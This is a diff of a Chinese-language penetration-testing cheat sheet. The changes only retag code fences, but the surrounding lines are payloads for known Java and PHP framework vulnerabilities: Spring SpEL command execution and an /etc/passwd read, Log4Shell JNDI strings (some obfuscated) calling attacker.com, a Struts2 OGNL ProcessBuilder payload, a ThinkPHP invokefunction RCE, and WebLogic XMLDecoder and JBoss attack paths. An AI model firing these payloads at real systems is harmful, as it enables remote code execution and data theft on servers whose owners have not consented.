@@ -16,7 +16,7 @@
 
 ### 利用
 
-```
+```text
 # 获取环境变量
 /actuator/env
 
@@ -31,13 +31,13 @@ POST: {"name":"test","value":"#{T(java.lang.Runtime).getRuntime().exec('whoami')
 
 ### 基础RCE
 
-```
+```text
 ${T(java.lang.Runtime).getRuntime().exec('id')}
 ```
 
 ### 读取文件
 
-```
+```text
 ${T(org.apache.commons.io.FileUtils).readFileToString(T(java.io.File).new('/etc/passwd'))}
 ```
 
@@ -47,14 +47,14 @@ ${T(org.apache.commons.io.FileUtils).readFileToString(T(java.io.File).new('/etc/
 
 ### 基础Payload
 
-```
+```text
 ${jndi:ldap://attacker.com/a}
 ${${::-j}${::-n}${::-d}${::-i}:${::-l}${::-d}${::-a}${::-p}://attacker.com/a}
 ```
 
 ### 变形Payload
 
-```
+```text
 ${jndi:rmi://attacker.com/Exploit}
 ${jndi:ldap://attacker.com/Exploit}
 ${${lower:j}ndi:${lower:l}dap://attacker.com/a}
@@ -99,7 +99,7 @@ java -jar shiro-attack-2.0.jar
 
 ### 基础Payload
 
-```
+```text
 %{#a=(new java.lang.ProcessBuilder('id')).redirectErrorStream(true).start(),#b=#a.getInputStream(),#c=new java.io.InputStreamReader(#b),#d=new java.io.BufferedReader(#c),#e=new char[4096],#d.read(#e),#t=#context.get('com.opensymphony.xwork2.dispatcher.HttpServletResponse'),#t.getWriter().write(new java.lang.String(#e))}
 ```
 
@@ -109,7 +109,7 @@ java -jar shiro-attack-2.0.jar
 
 ### 基础Payload
 
-```
+```text
 ?s=index/think\app/invokefunction&function=call_user_func_array&vars[0]=system&vars[1][]=whoami
 ```
 
@@ -121,7 +121,7 @@ java -jar shiro-attack-2.0.jar
 
 ### 密钥利用
 
-```
+```text
 php artisan tinker
 ```
 
@@ -131,7 +131,7 @@ php artisan tinker
 
 ### XMLDecoder
 
-```
+```http
 POST /wls-wsat/CoordinatorPortType
 Content-Type: text/xml
 
@@ -145,7 +145,7 @@ Content-Type: text/xml
 
 ### 攻击路径
 
-```
+```text
 /invoker/JMXInvokerServlet
 /admin-console
 ```
